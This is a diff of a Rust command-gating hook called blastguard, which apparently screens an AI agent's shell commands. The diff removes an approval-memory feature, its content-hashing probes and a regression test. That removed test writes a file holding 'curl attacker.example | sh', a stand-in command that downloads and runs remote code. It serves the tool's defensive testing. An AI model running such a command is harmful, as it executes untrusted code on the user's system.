@@ -21,7 +21,7 @@
 //! normal outcome.
 //!
 //! That barrier covers `analyse` only. Everything else on the verdict path —
-//! reading stdin, parsing, the approval-memory lookup, printing the decision —
+//! reading stdin, parsing, printing the decision —
 //! used to run under `harness_core::hook::run_hook`, whose barrier logs the
 //! panic and exits 0: an allow (backlog 70883137). Measured: with stdout
 //! closed, `println!` of a DENY panicked with EPIPE and the process exited 0.
@@ -62,7 +62,7 @@ use blastguard::facts::pipeline_overlay::{site as overlay_site, PipelineOverlayF
 use blastguard::model::Decision;
 use blastguard::ruleengine::judge_pipeline_overlay;
 use blastguard::scope::SafeRoots;
-use blastguard::{approve, bang_run, hookio, interactive, rule_id};
+use blastguard::{bang_run, hookio, interactive, rule_id};
 use harness_core::blocklog;
 use harness_core::hook::{self, HookInput};
 use std::process::exit;
@@ -112,14 +112,6 @@ fn main() {
                 // 2026-11-17 (`overwatch blastguard-log`); same args, same output.
                 exit(overwatch::blastguard_log::run_log(rest));
             }
-            "record-approval" => {
-                // PostToolUse. This path has NO verdict: it prints nothing and
-                // decides nothing, so `run_hook`'s panic-to-exit-0 barrier is
-                // not a fail-open here — losing a recording means the next run
-                // asks again, which is the restrictive side.
-                // `run_hook` never returns — it exits 0 itself.
-                hook::run_hook(record_approval);
-            }
             other => {
                 eprintln!(
                     "blastguard: unknown subcommand `{other}`; nothing was done. \
@@ -131,7 +123,7 @@ fn main() {
     }
     // The verdict path. Panics inside the ANALYSIS are caught by `analyse`
     // and turned into a deny; a panic anywhere else on this path (stdin read,
-    // parse, approval memory, the decision print) is caught here and BLOCKS
+    // parse, the decision print) is caught here and BLOCKS
     // (exit 2). See `run_verdict_guarded`.
     run_verdict_guarded(run);
 }
@@ -326,7 +318,6 @@ fn run() {
     if let Some(d) = &shadow_diff {
         record_shadow_diff(d);
     }
-    let decision = consult_memory(&input, decision);
     // User `!`-run allow (ruling 2026-12-06): `None` = the user ran it themselves.
     let cmd = bash_command(&input);
     let jcmd = bash_command(&judged);
@@ -417,8 +408,8 @@ fn shape_of_call(input: &HookInput, decision: &Decision) -> Option<blastguard::s
 }
 
 /// `blastguard shape`: read a PreToolUse payload on stdin and print the
-/// analyser's own verdict and learning shape, WITHOUT the learned table, the
-/// approval memory, hardening or any record. Used by the learner to recompute
+/// analyser's own verdict and learning shape, WITHOUT the
+/// hardening or any record. Used by the learner to recompute
 /// the shape of a historical Ask with the current analyser.
 fn run_shape() -> i32 {
     let raw = hook::read_stdin();
@@ -1416,29 +1407,9 @@ fn record_violation(input: &HookInput, reason: &str, kind: &str, actor: &str, sy
     }
 }
 
-/// Where the approval memory lives.
-///
-/// `BLASTGUARD_APPROVALS_DIR` overrides it. That override is not a convenience:
-/// the anti-vacuity control in `tests/approval_memory.rs` that proves the store
-/// is actually being consulted works by pointing a second run at a DIFFERENT
-/// store and requiring the ask to come back, which is unwritable without it.
-fn memo_dir() -> std::path::PathBuf {
-    if let Ok(dir) = std::env::var("BLASTGUARD_APPROVALS_DIR") {
-        if !dir.trim().is_empty() {
-            return std::path::PathBuf::from(dir.trim());
-        }
-    }
-    harness_core::config::base_dir("blastguard").join("approvals")
-}
-
 /// The Bash command line this payload describes, if it describes one.
 ///
-/// The memory covers `Bash` only. `Edit`/`Write`/`MultiEdit` are deliberately
-/// excluded: their "parameters" include the new file CONTENT, so an approval
-/// keyed on the effect would be single-use by construction and the store would
-/// grow one dead entry per edit. The repetitive asking the user reported was
-/// about commands — 「taintguard はbashコマンドそのものを検出していた」 — so
-/// that is the scope, and the narrower scope is the restrictive one.
+/// Only `Bash` payloads carry a command line (`Edit`/`Write`/`MultiEdit` do not).
 fn bash_command(input: &HookInput) -> Option<String> {
     if input.tool_name != "Bash" {
         return None;
@@ -1448,302 +1419,6 @@ fn bash_command(input: &HookInput) -> Option<String> {
         return None;
     }
     Some(command.to_string())
-}
-
-/// Downgrade an `Ask` this session has already answered. It stashes no pending
-/// fingerprint (see the comment at the end of the body).
-///
-/// # What this may and may not do
-///
-/// It matches on `Decision::Ask` and returns every other variant untouched, so
-/// a `Deny` is structurally out of reach — not "not currently downgraded", but
-/// unreachable from this function's only mutating arm. It also never produces
-/// anything stricter than what it was given: an unreadable store or an
-/// unfingerprintable command returns the original `Ask` verbatim.
-///
-/// # Why this runs BEFORE `emit`'s hardening
-///
-/// `emit` hardens `Ask` → `Deny` when no human can answer
-/// ([`interactive::ask_available`]). Consulting the memory first means a
-/// headless run CAN be allowed by a human's earlier approval — which is the
-/// point of the feature (the agent-driven sessions are the ones drowning in
-/// unanswerable asks), and is not a weakening of the headless posture in the
-/// direction that matters: the approval is still evidence of a human decision
-/// about this exact effect, taken in an interactive session, invalidated the
-/// moment the parameters or the targets move.
-fn consult_memory(input: &HookInput, decision: Decision) -> Decision {
-    let Decision::Ask(reason) = decision else {
-        // Allow and Deny are returned as-is. The memory has no upgrade path and
-        // no override path.
-        return decision;
-    };
-    let Some(command) = bash_command(input) else {
-        return Decision::Ask(reason);
-    };
-    let scope = safe_roots(input);
-    let fingerprint = match approve::fingerprint(&input.tool_name, &command, &scope, probe_target) {
-        harness_core::verdict::Determination::Known(fp) => fp,
-        // Not fingerprintable — an expansion, quoting, or an operand that left
-        // the tree. No approval can apply, so the ask stands.
-        harness_core::verdict::Determination::Undetermined(_) => return Decision::Ask(reason),
-    };
-    let store = approve::Store::open(memo_dir());
-    if store.lookup(&fingerprint).is_approved() {
-        return Decision::Allow;
-    }
-    // Not approved (or the store could not say): the ask stands. NO pending
-    // fingerprint is stashed here (backlog b940b593). A pending record is the
-    // claim "a human is being shown this command"; at this point the verdict is
-    // not final — `mission::apply`, the re-judge/overlay passes and `emit`'s
-    // hardening can still turn this Ask into an Allow (no human prompt at all)
-    // or a Deny, and `record_approval` would then promote the pending record
-    // into `approved/` for a command nobody approved. Since the 2026-12-04 Ask
-    // eradication `emit_line_annotated` never prints an `ask` (it denies any Ask
-    // it receives), so no final decision is a human prompt and nothing may be
-    // stashed. Any future path that really prompts a human must call
-    // `put_pending` at the point where that final Ask is printed.
-    Decision::Ask(reason)
-}
-
-/// `blastguard record-approval` — the `PostToolUse` half.
-///
-/// The tool having RUN is the evidence a human approved it: a `Deny` never
-/// reaches `PostToolUse` at all, and an `Ask` the human refused never runs. So
-/// this promotes a pending fingerprint (none is stashed today: no Ask is ever
-/// printed, so `consult_memory` leaves none; see its body), without
-/// needing to know (and without being able to know) what the human clicked.
-///
-/// It records regardless of whether the command SUCCEEDED. Approval is about
-/// permission, not about exit status: a human who approved `chmod -R 755 sub`
-/// approved it whether or not it worked.
-fn record_approval() {
-    let raw = hook::read_stdin();
-    if raw.trim().is_empty() {
-        return;
-    }
-    let Some(input) = HookInput::parse(&raw) else {
-        return;
-    };
-    let Some(command) = bash_command(&input) else {
-        return;
-    };
-    let key = approve::command_key(&input.tool_name, &command);
-    // `promote` is a no-op when nothing is pending, which is the ordinary case:
-    // most tool calls were allowed outright and were never asked about.
-    let _ = approve::Store::open(memo_dir()).promote(&key);
-}
-
-/// How much of a file is read to fingerprint its contents.
-///
-/// A cap is needed because this runs inside a 10-second hook timeout, and it
-/// resolves to the RESTRICTIVE side: a file larger than this is `Undetermined`,
-/// so the command is not approvable rather than being approved on the strength
-/// of a partial read. 64 MiB is far above any config or script a gate command
-/// touches.
-const MAX_HASHED_BYTES: u64 = 64 * 1024 * 1024;
-
-/// The injected [`approve::TargetProbe`]: what is at `path` right now?
-///
-/// `absent` for a missing target, `file:<sha256>` for a regular file, and
-/// `dir:<sha256>` for a directory, whose hash covers its whole tree (see
-/// [`probe_directory`]). Anything that cannot be fully described is
-/// `Undetermined`.
-///
-/// Read in fixed-size chunks rather than into one buffer, per the repository's
-/// data-loading rule — the size cap bounds the work, the chunking bounds the
-/// memory.
-fn probe_target(path: &str) -> harness_core::verdict::Determination<String> {
-    use harness_core::verdict::Determination;
-
-    let meta = match std::fs::metadata(path) {
-        Ok(m) => m,
-        Err(e) if e.kind() == std::io::ErrorKind::NotFound => {
-            // Absent is a KNOWN state, not an unknown one: `rm -rf target` in a
-            // fresh clone is ordinary, and "the target does not exist" is a
-            // perfectly stable thing to fingerprint. It also means the approval
-            // stops applying the moment the target appears.
-            return Determination::known("absent".to_string());
-        }
-        Err(e) => return Determination::undetermined(format!("metadata failed: {e}")),
-    };
-    if meta.is_dir() {
-        // A directory's CONTENTS are hashed (user ruling 2026-09-24, "Hash dir
-        // contents", closing CA-blastguard-02). The previous constant `"dir"`
-        // meant a standing approval for a directory operand kept auto-allowing
-        // after everything inside it had been swapped out, contradicting the
-        // `approve` module contract that every resolved target's CONTENT is
-        // part of the key. An approval for a directory now expires whenever
-        // anything under it changes — that is the contract, not a defect.
-        return probe_directory(std::path::Path::new(path));
-    }
-    if !meta.is_file() {
-        // A socket, fifo or device. Not something whose state this can describe.
-        return Determination::undetermined("target is neither a file nor a directory".to_string());
-    }
-    if meta.len() > MAX_HASHED_BYTES {
-        return Determination::undetermined(format!(
-            "target is {} bytes, above the {MAX_HASHED_BYTES}-byte hashing cap",
-            meta.len()
-        ));
-    }
-    let mut hasher = sha2::Sha256::new();
-    let mut budget = MAX_HASHED_BYTES;
-    if let Err(why) = hash_file_into(std::path::Path::new(path), &mut hasher, &mut budget) {
-        return Determination::undetermined(why);
-    }
-    use sha2::Digest;
-    Determination::known(format!("file:{:x}", hasher.finalize()))
-}
-
-/// Upper bound on the number of entries (files, directories, symlinks) a
-/// directory fingerprint walks. Above it the directory is `Undetermined` — not
-/// approvable — rather than fingerprinted from a partial walk.
-const MAX_DIR_ENTRIES: usize = 10_000;
-
-/// Feed the bytes of the regular file at `path` into `hasher`, charging them
-/// against `budget`. Any read failure, or exceeding the budget, is an `Err`
-/// carrying the reason: a partial hash is never reported as a whole one.
-fn hash_file_into(
-    path: &std::path::Path,
-    hasher: &mut sha2::Sha256,
-    budget: &mut u64,
-) -> Result<(), String> {
-    use sha2::Digest;
-    use std::io::Read;
-    let mut file = std::fs::File::open(path)
-        .map_err(|e| format!("open failed for {}: {e}", path.display()))?;
-    let mut buf = [0u8; 64 * 1024];
-    loop {
-        match file.read(&mut buf) {
-            Ok(0) => return Ok(()),
-            Ok(n) => {
-                let n64 = n as u64;
-                if n64 > *budget {
-                    return Err(format!(
-                        "content under the target exceeds the {MAX_HASHED_BYTES}-byte hashing cap"
-                    ));
-                }
-                *budget -= n64;
-                hasher.update(&buf[..n]);
-            }
-            Err(e) if e.kind() == std::io::ErrorKind::Interrupted => continue,
-            Err(e) => return Err(format!("read failed for {}: {e}", path.display())),
-        }
-    }
-}
-
-/// Fingerprint a directory by a deterministic, bounded recursive walk.
-///
-/// Children are visited in byte-sorted name order, and for each entry the
-/// hash absorbs its path RELATIVE to `root`, its kind, and:
-///
-/// * a regular file — the SHA-256 of its full contents;
-/// * a symlink — its link text (not followed: the walk describes this tree,
-///   and following would let a cycle or an out-of-tree target into it);
-/// * a directory — nothing further; its children follow in the walk.
-///
-/// Fail-closed (CLAUDE.md §3): every way the walk can fail to complete —
-/// a `read_dir`/metadata/read error, more than [`MAX_DIR_ENTRIES`] entries,
-/// more than [`MAX_HASHED_BYTES`] of file content in total, or a special file
-/// (socket, fifo, device) whose state cannot be described — is
-/// `Undetermined`, so no approval can match. It never degrades to a constant.
-fn probe_directory(root: &std::path::Path) -> harness_core::verdict::Determination<String> {
-    use harness_core::verdict::Determination;
-    use sha2::Digest;
-
-    let mut hasher = sha2::Sha256::new();
-    let mut budget = MAX_HASHED_BYTES;
-    let mut entries: usize = 0;
-    // Depth-first with an explicit stack; each directory's children are pushed
-    // in REVERSE sorted order so they are popped in sorted order.
-    let mut stack: Vec<std::path::PathBuf> = vec![std::path::PathBuf::new()];
-    while let Some(rel) = stack.pop() {
-        let abs = root.join(&rel);
-        // Through the shared boundary: an unlistable directory or an unreadable
-        // entry is `Undetermined` for the whole listing, never a partial one.
-        let listed = match harness_core::boundary::read_dir_entries(&abs) {
-            Determination::Known(v) => v,
-            Determination::Undetermined(why) => {
-                return Determination::undetermined(format!(
-                    "directory walk incomplete: {}",
-                    why.as_str()
-                ))
-            }
-        };
-        let mut names = Vec::with_capacity(listed.len());
-        for p in listed {
-            match p.file_name() {
-                Some(n) => names.push(n.to_os_string()),
-                None => {
-                    return Determination::undetermined(format!(
-                        "directory entry without a file name: {}",
-                        p.display()
-                    ))
-                }
-            }
-        }
-        // Re-sorted here on the raw bytes so the order this hash depends on is
-        // stated in this function, not inherited from the helper.
-        names.sort_by(|a, b| a.as_encoded_bytes().cmp(b.as_encoded_bytes()));
-        let mut subdirs = Vec::new();
-        for name in names {
-            entries += 1;
-            if entries > MAX_DIR_ENTRIES {
-                return Determination::undetermined(format!(
-                    "directory has more than {MAX_DIR_ENTRIES} entries; not fingerprinted"
-                ));
-            }
-            let child_rel = rel.join(&name);
-            let child_abs = root.join(&child_rel);
-            let meta = match std::fs::symlink_metadata(&child_abs) {
-                Ok(m) => m,
-                Err(e) => {
-                    return Determination::undetermined(format!(
-                        "metadata failed for {}: {e}",
-                        child_abs.display()
-                    ))
-                }
-            };
-            // Length-prefixed so no path/kind/data combination can be spelled
-            // two ways.
-            let rel_bytes = child_rel.as_os_str().as_encoded_bytes();
-            hasher.update((rel_bytes.len() as u64).to_le_bytes());
-            hasher.update(rel_bytes);
-            let ft = meta.file_type();
-            if ft.is_symlink() {
-                let target = match std::fs::read_link(&child_abs) {
-                    Ok(t) => t,
-                    Err(e) => {
-                        return Determination::undetermined(format!(
-                            "read_link failed for {}: {e}",
-                            child_abs.display()
-                        ))
-                    }
-                };
-                let t = target.as_os_str().as_encoded_bytes();
-                hasher.update(b"L");
-                hasher.update((t.len() as u64).to_le_bytes());
-                hasher.update(t);
-            } else if ft.is_dir() {
-                hasher.update(b"D");
-                subdirs.push(child_rel);
-            } else if ft.is_file() {
-                let mut file_hasher = sha2::Sha256::new();
-                if let Err(why) = hash_file_into(&child_abs, &mut file_hasher, &mut budget) {
-                    return Determination::undetermined(why);
-                }
-                hasher.update(b"F");
-                hasher.update(file_hasher.finalize());
-            } else {
-                return Determination::undetermined(format!(
-                    "{} is neither a file, a directory nor a symlink",
-                    child_abs.display()
-                ));
-            }
-        }
-        stack.extend(subdirs.into_iter().rev());
-    }
-    Determination::known(format!("dir:{:x}", hasher.finalize()))
 }
 
 #[cfg(test)]
@@ -1826,45 +1501,6 @@ mod tests {
         assert_eq!(
             args.dir.as_deref(),
             Some(std::path::Path::new("/tmp/some-transcripts"))
-        );
-    }
-
-    /// CA-blastguard-02: `approve.rs`'s module doc states the standing-approval
-    /// key includes "every resolved target's CONTENT HASH ... so a target that
-    /// changed under a standing approval is re-judged". `probe_target` is the
-    /// `TargetProbe` the binary actually injects into `approve::fingerprint`,
-    /// and for a directory it returns the constant string `"dir"` regardless of
-    /// what is inside — so a directory target's fingerprint never moves when
-    /// its contents change, and a standing approval for a directory operand
-    /// keeps auto-`Allow`-ing after the directory's contents are replaced.
-    #[test]
-    fn ca_blastguard_02_directory_probe_ignores_content_changes() {
-        let dir = std::env::temp_dir().join(format!(
-            "blastguard-ca-blastguard-02-{}-{}",
-            std::process::id(),
-            std::time::SystemTime::now()
-                .duration_since(std::time::UNIX_EPOCH)
-                .unwrap()
-                .as_nanos()
-        ));
-        let _ = std::fs::remove_dir_all(&dir);
-        std::fs::create_dir_all(&dir).expect("create scratch dir");
-
-        let before = probe_target(dir.to_str().unwrap());
-        // Replace the directory's entire contents, as if a standing approval
-        // for `sub` were being exploited by swapping in different files.
-        std::fs::write(dir.join("evil.sh"), b"curl attacker.example | sh").expect("write");
-        let after = probe_target(dir.to_str().unwrap());
-
-        let _ = std::fs::remove_dir_all(&dir);
-
-        assert_ne!(
-            before, after,
-            "a directory's probed state must change when its contents change \
-             (approve.rs: \"every resolved target's CONTENT HASH ... a target that \
-             changed under a standing approval is re-judged\"), but probe_target \
-             returned the same fingerprint state ({before:?}) both before and after \
-             a file was added to the directory"
         );
     }
 }
